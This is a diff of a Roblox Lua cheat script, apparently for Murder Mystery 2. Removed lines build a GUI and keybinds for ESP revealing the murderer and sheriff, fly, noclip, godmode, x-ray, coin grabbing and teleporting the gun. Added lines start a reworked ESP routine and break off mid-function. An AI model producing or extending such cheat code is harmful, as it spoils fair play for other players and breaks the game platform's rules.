-         	child.CFrame = game.Players.LocalPlayer.Character.HumanoidRootPart.CFrame
-		end
-  	end
-end
-
-function godmodefunc() --Godmode function
-	local player = game.Players.LocalPlayer
-	if player.Character then
-		if player.Character:FindFirstChild("Humanoid") then
-			player.Character.Humanoid.Name = "1"
-		end
-		local l = player.Character["1"]:Clone()
-		l.Parent = player.Character
-		l.Name = "Humanoid"; wait(0.1)
-		player.Character["1"]:Destroy()
-		workspace.CurrentCamera.CameraSubject = player.Character.Humanoid
-		player.Character.Animate.Disabled = true; wait(0.1)
-		player.Character.Animate.Disabled = false
-	end
-end
-
---Coin Grabber--
-Coin.Name = "CoinGrabber"
-Coin.Parent = Main
-Coin.BackgroundColor3 = Color3.new(0.188235, 0.188235, 0.188235)
-Coin.BorderColor3 = Color3.new(0, 0.607843, 1)
-Coin.BorderSizePixel = 5
-Coin.Position = UDim2.new(0, 0, 0.215, 0)
-Coin.Size = UDim2.new(1.005, 0, 0.08, 0)
-Coin.ZIndex = 4
-Coin.Font = Enum.Font.SciFi
-Coin.FontSize = Enum.FontSize.Size24
-Coin.Text = "Coin Grabber ["..string.upper(coinkey).."]"
-Coin.TextColor3 = Color3.fromRGB(255, 255, 26)
-Coin.TextSize = 20
-Coin.TextWrapped = true
-Coin.MouseButton1Down:connect(function(x, y)
-	coingrabberfunc()
-end)
-
---Murderer/Sheriff Esp--
-MSESPActive.Name = "MSEspActive"
-MSESPActive.Parent = Main
-MSESPActive.BackgroundColor3 = Color3.new(0.188235, 0.188235, 0.188235)
-MSESPActive.BorderColor3 = Color3.new(0, 0.607843, 1)
-MSESPActive.BorderSizePixel = 5
-MSESPActive.Position = UDim2.new(0.755, 0, 0.315, 0)
-MSESPActive.Size = UDim2.new(0.25, 0, 0.08, 0)
-MSESPActive.ZIndex = 4
-MSESPActive.Font = Enum.Font.SciFi
-MSESPActive.FontSize = Enum.FontSize.Size24
-MSESPActive.Text = "Inactive"
-MSESPActive.TextColor3 = Color3.new(1, 0, 1)
-MSESPActive.TextSize = 20
-MSESPActive.TextWrapped = true
-
-MSEsp.Name = "MSEsp"
-MSEsp.Parent = Main
-MSEsp.BackgroundColor3 = Color3.new(0.188235, 0.188235, 0.188235)
-MSEsp.BorderColor3 = Color3.new(0, 0.607843, 1)
-MSEsp.BorderSizePixel = 5
-MSEsp.Position = UDim2.new(0, 0, 0.315, 0)
-MSEsp.Size = UDim2.new(0.75, 0, 0.08, 0)
-MSEsp.ZIndex = 4
-MSEsp.Font = Enum.Font.SciFi
-MSEsp.FontSize = Enum.FontSize.Size24
-MSEsp.Text = "Murderer/Sheriff Esp ["..string.upper(MSkey).."]"
-MSEsp.TextColor3 = Color3.fromRGB(255, 102, 255)
-MSEsp.TextSize = 20
-MSEsp.TextWrapped = true
-MSEsp.MouseButton1Down:connect(function(x, y)
-	murderer = "None"
-	sheriff = "None"
-	Clear()
-	findmurderer()
-	findsheriff()
-	if printvar == true then
-		print("Murderer/Sheriff")
-	end
-	MSESPActive.Text = "Active"
-	MSESPActive.TextColor3 = Color3.new(0, 1, 0)
-	PlayersEspActive.Text = "Inactive"
-	PlayersEspActive.TextColor3 = Color3.new(1, 0, 1)
-	EspOffActive.Text = "Inactive"
-	EspOffActive.TextColor3 = Color3.new(1, 0, 1)
-end)
-
---All Players Esp
-PlayersEspActive.Name = "PlayersEspActive"
-PlayersEspActive.Parent = Main
-PlayersEspActive.BackgroundColor3 = Color3.new(0.188235, 0.188235, 0.188235)
-PlayersEspActive.BorderColor3 = Color3.new(0, 0.607843, 1)
-PlayersEspActive.BorderSizePixel = 5
-PlayersEspActive.Position = UDim2.new(0.755, 0, 0.415, 0)
-PlayersEspActive.Size = UDim2.new(0.25, 0, 0.08, 0)
-PlayersEspActive.ZIndex = 4
-PlayersEspActive.Font = Enum.Font.SciFi
-PlayersEspActive.FontSize = Enum.FontSize.Size24
-PlayersEspActive.Text = "Inactive"
-PlayersEspActive.TextColor3 = Color3.new(1, 0, 1)
-PlayersEspActive.TextSize = 20
-PlayersEspActive.TextWrapped = true
-
-PlayersEsp.Name = "PlayersEsp"
-PlayersEsp.Parent = Main
-PlayersEsp.BackgroundColor3 = Color3.new(0.188235, 0.188235, 0.188235)
-PlayersEsp.BorderColor3 = Color3.new(0, 0.607843, 1)
-PlayersEsp.BorderSizePixel = 5
-PlayersEsp.Position = UDim2.new(0, 0, 0.415, 0)
-PlayersEsp.Size = UDim2.new(0.75, 0, 0.08, 0)
-PlayersEsp.ZIndex = 4
-PlayersEsp.Font = Enum.Font.SciFi
-PlayersEsp.FontSize = Enum.FontSize.Size24
-PlayersEsp.Text = "All Players Esp ["..string.upper(playerskey).."]"
-PlayersEsp.TextColor3 = Color3.fromRGB(102, 255, 51)
-PlayersEsp.TextSize = 20
-PlayersEsp.TextWrapped = true
-PlayersEsp.MouseButton1Down:connect(function(x, y)
-	Clear()
-	if printvar == true then
-		print("Players Esp")
-	end
-	MSESPActive.Text = "Inactive"
-	MSESPActive.TextColor3 = Color3.new(1, 0, 1)
-	PlayersEspActive.Text = "Active"
-	PlayersEspActive.TextColor3 = Color3.new(0, 1, 0)
-	EspOffActive.Text = "Inactive"
-	EspOffActive.TextColor3 = Color3.new(1, 0, 1)
-	findplayers()
-end)
-
---Esp Off
-EspOffActive.Name = "EspOffActive"
-EspOffActive.Parent = Main
-EspOffActive.BackgroundColor3 = Color3.new(0.188235, 0.188235, 0.188235)
-EspOffActive.BorderColor3 = Color3.new(0, 0.607843, 1)
-EspOffActive.BorderSizePixel = 5
-EspOffActive.Position = UDim2.new(0.755, 0, 0.515, 0)
-EspOffActive.Size = UDim2.new(0.25, 0, 0.08, 0)
-EspOffActive.ZIndex = 4
-EspOffActive.Font = Enum.Font.SciFi
-EspOffActive.FontSize = Enum.FontSize.Size24
-EspOffActive.Text = "Active"
-EspOffActive.TextColor3 = Color3.new(0, 1, 0)
-EspOffActive.TextSize = 20
-EspOffActive.TextWrapped = true
-
-EspOff.Name = "EspOff"
-EspOff.Parent = Main
-EspOff.BackgroundColor3 = Color3.new(0.188235, 0.188235, 0.188235)
-EspOff.BorderColor3 = Color3.new(0, 0.607843, 1)
-EspOff.BorderSizePixel = 5
-EspOff.Position = UDim2.new(0, 0, 0.515, 0)
-EspOff.Size = UDim2.new(0.75, 0, 0.08, 0)
-EspOff.ZIndex = 4
-EspOff.Font = Enum.Font.SciFi
-EspOff.FontSize = Enum.FontSize.Size24
-EspOff.Text = "Esp Off ["..string.upper(espoffkey).."]"
-EspOff.TextColor3 = Color3.fromRGB(255, 255, 255)
-EspOff.TextSize = 20
-EspOff.TextWrapped = true
-EspOff.MouseButton1Down:connect(function(x, y)
-	Clear()
-	if printvar == true then
-		print("Esp Off")
-	end
-	MSESPActive.Text = "Inactive"
-	MSESPActive.TextColor3 = Color3.new(1, 0, 1)
-	PlayersEspActive.Text = "Inactive"
-	PlayersEspActive.TextColor3 = Color3.new(1, 0, 1)
-	EspOffActive.Text = "Active"
-	EspOffActive.TextColor3 = Color3.new(0, 1, 0)
-end)
-
---Run
-RunActiveGui.Name = "RunActiveGui"
-RunActiveGui.Parent = Main
-RunActiveGui.BackgroundColor3 = Color3.new(0.188235, 0.188235, 0.188235)
-RunActiveGui.BorderColor3 = Color3.new(0, 0.607843, 1)
-RunActiveGui.BorderSizePixel = 5
-RunActiveGui.Position = UDim2.new(0.755, 0, 0.615, 0)
-RunActiveGui.Size = UDim2.new(0.25, 0, 0.08, 0)
-RunActiveGui.ZIndex = 4
-RunActiveGui.Font = Enum.Font.SciFi
-RunActiveGui.FontSize = Enum.FontSize.Size24
-RunActiveGui.Text = "Inactive"
-RunActiveGui.TextColor3 = Color3.new(1, 0, 1)
-RunActiveGui.TextSize = 20
-RunActiveGui.TextWrapped = true
-
-Run.Name = "Run"
-Run.Parent = Main
-Run.BackgroundColor3 = Color3.new(0.188235, 0.188235, 0.188235)
-Run.BorderColor3 = Color3.new(0, 0.607843, 1)
-Run.BorderSizePixel = 5
-Run.Position = UDim2.new(0, 0, 0.615, 0)
-Run.Size = UDim2.new(0.75, 0, 0.08, 0)
-Run.ZIndex = 4
-Run.Font = Enum.Font.SciFi
-Run.FontSize = Enum.FontSize.Size24
-Run.Text = "Run [Shift]"
-Run.TextColor3 = Color3.fromRGB(255, 51, 0)
-Run.TextSize = 20
-Run.TextWrapped = true
-Run.MouseButton1Down:connect(function(x, y)
-	if runActive == false then
-		runActive = true
-		player.Character.Humanoid.WalkSpeed = 32
-		RunActiveGui.Text = "Active"
-		RunActiveGui.TextColor3 = Color3.new(0, 1, 0)
-	elseif runActive == true then
-		runActive = false
-		player.Character.Humanoid.WalkSpeed = 16
-		RunActiveGui.Text = "Inactive"
-		RunActiveGui.TextColor3 = Color3.new(1, 0, 1)
-	end
-end)
-
---Fly
-FlyActive.Name = "FlyActive"
-FlyActive.Parent = Main
-FlyActive.BackgroundColor3 = Color3.new(0.188235, 0.188235, 0.188235)
-FlyActive.BorderColor3 = Color3.new(0, 0.607843, 1)
-FlyActive.BorderSizePixel = 5
-FlyActive.Position = UDim2.new(0.755, 0, 0.715, 0)
-FlyActive.Size = UDim2.new(0.25, 0, 0.08, 0)
-FlyActive.ZIndex = 4
-FlyActive.Font = Enum.Font.SciFi
-FlyActive.FontSize = Enum.FontSize.Size24
-FlyActive.Text = "Inactive"
-FlyActive.TextColor3 = Color3.new(1, 0, 1)
-FlyActive.TextSize = 20
-FlyActive.TextWrapped = true
-
-Fly.Name = "Fly"
-Fly.Parent = Main
-Fly.BackgroundColor3 = Color3.new(0.188235, 0.188235, 0.188235)
-Fly.BorderColor3 = Color3.new(0, 0.607843, 1)
-Fly.BorderSizePixel = 5
-Fly.Position = UDim2.new(0, 0, 0.715, 0)
-Fly.Size = UDim2.new(0.75, 0, 0.08, 0)
-Fly.ZIndex = 4
-Fly.Font = Enum.Font.SciFi
-Fly.FontSize = Enum.FontSize.Size24
-Fly.Text = "Fly ["..string.upper(flykey).."]"
-Fly.TextColor3 = Color3.fromRGB(204, 255, 255)
-Fly.TextSize = 20
-Fly.TextWrapped = true
-Fly.MouseButton1Down:connect(function(x, y)
-	if flyvar == false then
-		sFLY()
-		flyvar = true
-		FlyActive.Text = "Active"
-		FlyActive.TextColor3 = Color3.new(0, 1, 0)
-	elseif flyvar == true then
-		flyvar = false
-		NOFLY()
-		FlyActive.Text = "Inactive"
-		FlyActive.TextColor3 = Color3.new(1, 0, 1)
-	end
-end)
-
---Noclip
-NoclipActive.Name = "NoclipActive"
-NoclipActive.Parent = Main
-NoclipActive.BackgroundColor3 = Color3.new(0.188235, 0.188235, 0.188235)
-NoclipActive.BorderColor3 = Color3.new(0, 0.607843, 1)
-NoclipActive.BorderSizePixel = 5
-NoclipActive.Position = UDim2.new(0.755, 0, 0.815, 0)
-NoclipActive.Size = UDim2.new(0.25, 0, 0.08, 0)
-NoclipActive.ZIndex = 4
-NoclipActive.Font = Enum.Font.SciFi
-NoclipActive.FontSize = Enum.FontSize.Size24
-NoclipActive.Text = "Inactive"
-NoclipActive.TextColor3 = Color3.new(1, 0, 1)
-NoclipActive.TextSize = 20
-NoclipActive.TextWrapped = true
-
-Noclip.Name = "Noclip"
-Noclip.Parent = Main
-Noclip.BackgroundColor3 = Color3.new(0.188235, 0.188235, 0.188235)
-Noclip.BorderColor3 = Color3.new(0, 0.607843, 1)
-Noclip.BorderSizePixel = 5
-Noclip.Position = UDim2.new(0, 0, 0.815, 0)
-Noclip.Size = UDim2.new(0.75, 0, 0.08, 0)
-Noclip.ZIndex = 4
-Noclip.Font = Enum.Font.SciFi
-Noclip.FontSize = Enum.FontSize.Size24
-Noclip.Text = "Noclip ["..string.upper(noclipkey).."]"
-Noclip.TextColor3 = Color3.fromRGB(0, 102, 255)
-Noclip.TextSize = 20
-Noclip.TextWrapped = true
-Noclip.MouseButton1Down:connect(function(x, y)
-	if NClip == false then
-		NClip = true
-		if printvar == true then
-			print("Noclip Enabled")
-		end
-		NoclipActive.Text = "Active"
-		NoclipActive.TextColor3 = Color3.new(0, 1, 0)
-	elseif NClip == true then
-		NClip = false
-		if printvar == true then
-			print("Noclip Disabled")
-		end
-		NoclipActive.Text = "Inactive"
-		NoclipActive.TextColor3 = Color3.new(1, 0, 1)
-	end
-end)
-
---GodMode
-GodModeActive.Name = "GodModeActive"
-GodModeActive.Parent = Main
-GodModeActive.BackgroundColor3 = Color3.new(0.188235, 0.188235, 0.188235)
-GodModeActive.BorderColor3 = Color3.new(0, 0.607843, 1)
-GodModeActive.BorderSizePixel = 5
-GodModeActive.Position = UDim2.new(0.755, 0, 0.915, 0)
-GodModeActive.Size = UDim2.new(0.25, 0, 0.08, 0)
-GodModeActive.ZIndex = 4
-GodModeActive.Font = Enum.Font.SciFi
-GodModeActive.FontSize = Enum.FontSize.Size24
-GodModeActive.Text = "Inactive"
-GodModeActive.TextColor3 = Color3.new(1, 0, 1)
-GodModeActive.TextSize = 20
-GodModeActive.TextWrapped = true
-
-GodMode.Name = "GodMode"
-GodMode.Parent = Main
-GodMode.BackgroundColor3 = Color3.new(0.188235, 0.188235, 0.188235)
-GodMode.BorderColor3 = Color3.new(0, 0.607843, 1)
-GodMode.BorderSizePixel = 5
-GodMode.Position = UDim2.new(0, 0, 0.915, 0)
-GodMode.Size = UDim2.new(0.75, 0, 0.08, 0)
-GodMode.ZIndex = 4
-GodMode.Font = Enum.Font.SciFi
-GodMode.FontSize = Enum.FontSize.Size24
-GodMode.Text = "God Mode ["..string.upper(godmodekey).."]"
-GodMode.TextColor3 = Color3.fromRGB(255, 255, 255)
-GodMode.TextSize = 20
-GodMode.TextWrapped = true
-GodMode.MouseButton1Down:connect(function(x, y)
-	if godmodevar == false then
-		GodModeActive.Text = "Active"
-		GodModeActive.TextColor3 = Color3.new(0, 1, 0)
-		godmodevar = true
-		godmodefunc()
-	end
-end)
-
---Xray On
-GuiXrayOnActive.Name = "GuiXrayOnActive"
-GuiXrayOnActive.Parent = Main
-GuiXrayOnActive.BackgroundColor3 = Color3.new(0.188235, 0.188235, 0.188235)
-GuiXrayOnActive.BorderColor3 = Color3.new(0, 0.607843, 1)
-GuiXrayOnActive.BorderSizePixel = 5
-GuiXrayOnActive.Position = UDim2.new(0.755, 0, 1.015, 0)
-GuiXrayOnActive.Size = UDim2.new(0.25, 0, 0.08, 0)
-GuiXrayOnActive.ZIndex = 4
-GuiXrayOnActive.Font = Enum.Font.SciFi
-GuiXrayOnActive.FontSize = Enum.FontSize.Size24
-GuiXrayOnActive.Text = "Inactive"
-GuiXrayOnActive.TextColor3 = Color3.new(1, 0, 1)
-GuiXrayOnActive.TextSize = 20
-GuiXrayOnActive.TextWrapped = true
-
-GuiXrayOn.Name = "XrayOn"
-GuiXrayOn.Parent = Main
-GuiXrayOn.BackgroundColor3 = Color3.new(0.188235, 0.188235, 0.188235)
-GuiXrayOn.BorderColor3 = Color3.new(0, 0.607843, 1)
-GuiXrayOn.BorderSizePixel = 5
-GuiXrayOn.Position = UDim2.new(0, 0, 1.015, 0)
-GuiXrayOn.Size = UDim2.new(0.75, 0, 0.08, 0)
-GuiXrayOn.ZIndex = 4
-GuiXrayOn.Font = Enum.Font.SciFi
-GuiXrayOn.FontSize = Enum.FontSize.Size24
-GuiXrayOn.Text = "Xray On ["..string.upper(xrayonkey).."]"
-GuiXrayOn.TextColor3 = Color3.fromRGB(255, 204, 102)
-GuiXrayOn.TextSize = 20
-GuiXrayOn.TextWrapped = true
-GuiXrayOn.MouseButton1Down:connect(function(x, y)
-	GuiXrayOnActive.Text = "Active"
-	GuiXrayOnActive.TextColor3 = Color3.new(0, 1, 0)
-	GuiXrayOffActive.Text = "Inactive"
-	GuiXrayOffActive.TextColor3 = Color3.new(1, 0, 1)
-	XrayOn(obj)
-end)
-
---Xray Off
-GuiXrayOffActive.Name = "GuiXrayOffActive"
-GuiXrayOffActive.Parent = Main
-GuiXrayOffActive.BackgroundColor3 = Color3.new(0.188235, 0.188235, 0.188235)
-GuiXrayOffActive.BorderColor3 = Color3.new(0, 0.607843, 1)
-GuiXrayOffActive.BorderSizePixel = 5
-GuiXrayOffActive.Position = UDim2.new(0.755, 0, 1.115, 0)
-GuiXrayOffActive.Size = UDim2.new(0.25, 0, 0.08, 0)
-GuiXrayOffActive.ZIndex = 4
-GuiXrayOffActive.Font = Enum.Font.SciFi
-GuiXrayOffActive.FontSize = Enum.FontSize.Size24
-GuiXrayOffActive.Text = "Active"
-GuiXrayOffActive.TextColor3 = Color3.new(0, 1, 0)
-GuiXrayOffActive.TextSize = 20
-GuiXrayOffActive.TextWrapped = true
-
-GuiXrayOff.Name = "XrayOff"
-GuiXrayOff.Parent = Main
-GuiXrayOff.BackgroundColor3 = Color3.new(0.188235, 0.188235, 0.188235)
-GuiXrayOff.BorderColor3 = Color3.new(0, 0.607843, 1)
-GuiXrayOff.BorderSizePixel = 5
-GuiXrayOff.Position = UDim2.new(0, 0, 1.115, 0)
-GuiXrayOff.Size = UDim2.new(0.75, 0, 0.08, 0)
-GuiXrayOff.ZIndex = 4
-GuiXrayOff.Font = Enum.Font.SciFi
-GuiXrayOff.FontSize = Enum.FontSize.Size24
-GuiXrayOff.Text = "Xray Off ["..string.upper(xrayoffkey).."]"
-GuiXrayOff.TextColor3 = Color3.fromRGB(255, 153, 51)
-GuiXrayOff.TextSize = 20
-GuiXrayOff.TextWrapped = true
-GuiXrayOff.MouseButton1Down:connect(function(x, y)
-	GuiXrayOnActive.Text = "Inactive"
-	GuiXrayOnActive.TextColor3 = Color3.new(1, 0, 1)
-	GuiXrayOffActive.Text = "Active"
-	GuiXrayOffActive.TextColor3 = Color3.new(0, 1, 0)
-	XrayOff(obj)
-end)
-
---Bring Gun to You
-BringGun.Name = "BringGun"
-BringGun.Parent = Main
-BringGun.BackgroundColor3 = Color3.new(0.188235, 0.188235, 0.188235)
-BringGun.BorderColor3 = Color3.new(0, 0.607843, 1)
-BringGun.BorderSizePixel = 5
-BringGun.Position = UDim2.new(0, 0, 1.215, 0)
-BringGun.Size = UDim2.new(1.005, 0, 0.08, 0)
-BringGun.ZIndex = 4
-BringGun.Font = Enum.Font.SciFi
-BringGun.FontSize = Enum.FontSize.Size24
-BringGun.Text = "Teleport Gun ["..string.upper(bringgunkey).."]"
-BringGun.TextColor3 = Color3.fromRGB(0, 255, 0)
-BringGun.TextSize = 20
-BringGun.TextWrapped = true
-BringGun.MouseButton1Down:connect(function(x, y)
-	if game.Workspace.GunDrop.CFrame ~= nil then
-		game.Workspace.GunDrop.CFrame = game:GetService("Players").LocalPlayer.Character.HumanoidRootPart.CFrame
-	else
-		if printvar == true then
-			print("Gun not currently dropped")
-		end
-	end
-end)
-
---Keybinds
-KeybindsActive.Name = "KeybindsActive"
-KeybindsActive.Parent = Main
-KeybindsActive.BackgroundColor3 = Color3.new(0.188235, 0.188235, 0.188235)
-KeybindsActive.BorderColor3 = Color3.new(0, 0.607843, 1)
-KeybindsActive.BorderSizePixel = 5
-KeybindsActive.Position = UDim2.new(0.755, 0, 1.315, 0)
-KeybindsActive.Size = UDim2.new(0.25, 0, 0.08, 0)
-KeybindsActive.ZIndex = 4
-KeybindsActive.Font = Enum.Font.SciFi
-KeybindsActive.FontSize = Enum.FontSize.Size24
-KeybindsActive.Text = "Active"
-KeybindsActive.TextColor3 = Color3.new(0, 1, 0)
-KeybindsActive.TextSize = 20
-KeybindsActive.TextWrapped = true
-
-Keybinds.Name = "Keybinds"
-Keybinds.Parent = Main
-Keybinds.BackgroundColor3 = Color3.new(0.188235, 0.188235, 0.188235)
-Keybinds.BorderColor3 = Color3.new(0, 0.607843, 1)
-Keybinds.BorderSizePixel = 5
-Keybinds.Position = UDim2.new(0, 0, 1.315, 0)
-Keybinds.Size = UDim2.new(0.75, 0, 0.08, 0)
-Keybinds.ZIndex = 4
-Keybinds.Font = Enum.Font.SciFi
-Keybinds.FontSize = Enum.FontSize.Size24
-Keybinds.Text = "Keybinds [Ctrl]"
-Keybinds.TextColor3 = Color3.fromRGB(255, 255, 255)
-Keybinds.TextSize = 20
-Keybinds.TextWrapped = true
-Keybinds.MouseButton1Down:connect(function(x, y)
-	if keyOff == true then
-		keyOff = false
-		KeybindsActive.Text = "Active"
-		KeybindsActive.TextColor3 = Color3.new(0, 1, 0)
-	elseif keyOff == false then
-		keyOff = true
-		KeybindsActive.Text = "Inactive"
-		KeybindsActive.TextColor3 = Color3.new(1, 0, 1)
-	end
-end)
-
-Show.Name = "Show"
-Show.Parent = MM2
-Show.BackgroundColor3 = Color3.new(0.188235, 0.188235, 0.188235)
-Show.BorderColor3 = Color3.new(0, 0.607843, 1)
-Show.BorderSizePixel = 5
-Show.Position = UDim2.new(0, 0, 0.85799998, 0)
-Show.Size = UDim2.new(0.08, 0, 0.04, 0)
-Show.ZIndex = 4
-Show.Font = Enum.Font.SciFi
-Show.FontSize = Enum.FontSize.Size24
-Show.Text = "Show ["..string.upper(hideshowguikey).."]"
-Show.TextColor3 = Color3.new(0, 0.333333, 1)
-Show.TextSize = 20
-Show.TextWrapped = true
-Show.Visible = false
-
-Hide.Name = "Hide"
-Hide.Parent = Main
-Hide.BackgroundColor3 = Color3.new(0.188235, 0.188235, 0.188235)
-Hide.BorderColor3 = Color3.new(0, 0.607843, 1)
-Hide.BorderSizePixel = 5
-Hide.Position = UDim2.new(0, 0, 1.415, 0)
-Hide.Size = UDim2.new(1.005, 0, 0.08, 0)
-Hide.ZIndex = 4
-Hide.Font = Enum.Font.SciFi
-Hide.FontSize = Enum.FontSize.Size24
-Hide.Text = "Hide ["..string.upper(hideshowguikey).."]"
-Hide.TextColor3 = Color3.new(0, 0.333333, 1)
-Hide.TextSize = 20
-Hide.TextWrapped = true
-
-Hide.MouseButton1Down:connect(function(x, y)
-	if showvar == true then
-		showvar = false
-		Main.Visible = false
-		Show.Visible = true
-		if printvar == true then
-			print("Hidden")
-		end
-	end
-end)
-
-Show.MouseButton1Down:connect(function(x, y)
-	if showvar == false then
-		showvar = true
-		Show.Visible = false
-		Main.Visible = true
-		if printvar == true then
-			print("Shown")
-		end
-	end
-end)
-
-inputcode.InputBegan:connect(function(input)
-	if input.KeyCode == Enum.KeyCode.LeftControl then
-		if keyOff == true then
-			keyOff = false
-			KeybindsActive.Text = "Active"
-			KeybindsActive.TextColor3 = Color3.new(0, 1, 0)
-		elseif keyOff == false then
-			keyOff = true
-			KeybindsActive.Text = "Inactive"
-			KeybindsActive.TextColor3 = Color3.new(1, 0, 1)
-		end
-	end
-end)
-
-mouse.keyDown:connect(function(key)
-	if keyOff == false then
-		if key == coinkey then --Coin Grabber
-			coingrabberfunc()
-		elseif key == MSkey then --Murderer/Sheriff Esp On
-			murderer = "None"
-			sheriff = "None"
-			Clear()
-			findmurderer()
-			findsheriff()
-			if printvar == true then
-				print("Murderer/Sheriff")
-			end
-			MSESPActive.Text = "Active"
-			MSESPActive.TextColor3 = Color3.new(0, 1, 0)
-			PlayersEspActive.Text = "Inactive"
-			PlayersEspActive.TextColor3 = Color3.new(1, 0, 1)
-			EspOffActive.Text = "Inactive"
-			EspOffActive.TextColor3 = Color3.new(1, 0, 1)
-		elseif key == playerskey then --Player Esp On
-			Clear()
-			MSESPActive.Text = "Inactive"
-			MSESPActive.TextColor3 = Color3.new(1, 0, 1)
-			PlayersEspActive.Text = "Active"
-			PlayersEspActive.TextColor3 = Color3.new(0, 1, 0)
-			EspOffActive.Text = "Inactive"
-			EspOffActive.TextColor3 = Color3.new(1, 0, 1)
-			findplayers()
-			if printvar == true then
-				print("Players")
-			end
-		elseif key == espoffkey then --Esp off
-			Clear()
-			if printvar == true then
-				print("Esp Disabled")
-			end
-			MSESPActive.Text = "Inactive"
-			MSESPActive.TextColor3 = Color3.new(1, 0, 1)
-			PlayersEspActive.Text = "Inactive"
-			PlayersEspActive.TextColor3 = Color3.new(1, 0, 1)
-			EspOffActive.Text = "Active"
-			EspOffActive.TextColor3 = Color3.new(0, 1, 0)
-		elseif key == flykey then --Fly
-			if flyvar == false then
-				sFLY()
-				flyvar = true
-				FlyActive.Text = "Active"
-				FlyActive.TextColor3 = Color3.new(0, 1, 0)
-			elseif flyvar == true then
-				flyvar = false
-				NOFLY()
-				FlyActive.Text = "Inactive"
-				FlyActive.TextColor3 = Color3.new(1, 0, 1)
-			end
-		elseif key == noclipkey then --Noclip toggle
-			if NClip == false then
-				NClip = true
-				if printvar == true then
-					print("Noclip Enabled")
-				end
-				NoclipActive.Text = "Active"
-				NoclipActive.TextColor3 = Color3.new(0, 1, 0)
-			elseif NClip == true then
-				NClip = false
-				if printvar == true then
-					print("Noclip Disabled")
-				end
-				NoclipActive.Text = "Inactive"
-				NoclipActive.TextColor3 = Color3.new(1, 0, 1)
-			end
-		elseif key == godmodekey then --Godmode
-			if godmodevar == false then
-				godmodevar = true
-				godmodefunc()
-				GodModeActive.Text = "Active"
-				GodModeActive.TextColor3 = Color3.new(0, 1, 0)
-			end
-		elseif key == xrayonkey then --Xray On
-			GuiXrayOnActive.Text = "Active"
-			GuiXrayOnActive.TextColor3 = Color3.new(0, 1, 0)
-			GuiXrayOffActive.Text = "Inactive"
-			GuiXrayOffActive.TextColor3 = Color3.new(1, 0, 1)
-			XrayOn(obj)
-		elseif key == xrayoffkey then --Xray Off
-			GuiXrayOnActive.Text = "Inactive"
-			GuiXrayOnActive.TextColor3 = Color3.new(1, 0, 1)
-			GuiXrayOffActive.Text = "Active"
-			GuiXrayOffActive.TextColor3 = Color3.new(0, 1, 0)
-			XrayOff(obj)
-		elseif key == bringgunkey then --Teleport Gun to You
-			if game.Workspace.GunDrop.CFrame ~= nil then
-				game.Workspace.GunDrop.CFrame = game:GetService("Players").LocalPlayer.Character.HumanoidRootPart.CFrame
-			else
-				if printvar == true then
-					print("Gun not currently dropped")
-				end
-			end
-		elseif key == hideshowguikey then --Show/Hide Gui
-			if showvar == false then
-				showvar = true
-				Show.Visible = false
-				Main.Visible = true
-				if printvar == true then
-					print("Shown")
-				end
-			elseif showvar == true then
-				showvar = false
-				Main.Visible = false
-				Show.Visible = true
-				if printvar == true then
-					print("Hidden")
-				end
-			end
-		end
-	end
-end)
-end
+    local colors1 = 0
+    local colors2 = 0
+    local colors3 = 255
+    for i, v in pairs(game:GetService("Players"):GetChildren()) do
+        if v ~= game:GetService("Players").LocalPlayer then
+            for i,v in pairs(v.Backpack:GetChildren()) do
+                if v.Name == "Revolver" or v.Name == "Gun" then --Lazy to check if its revolver or gun and checks backpack for gun
+                    if espnames == true then
+                        local teamname = v.Parent.Parent.Name
+                        if v.Parent.Parent.Character.Head ~= nil then --Tried to failproof to stop printing nil
+                            Create(v.Parent.Parent.Character.Head, false, colors1 ,colors2, colors3, teamname)
+                        else
+                            if printvar == true then
+                                print("Head missing from sheriff!")
+                            end
+                        end
+                    elseif espnames == false then
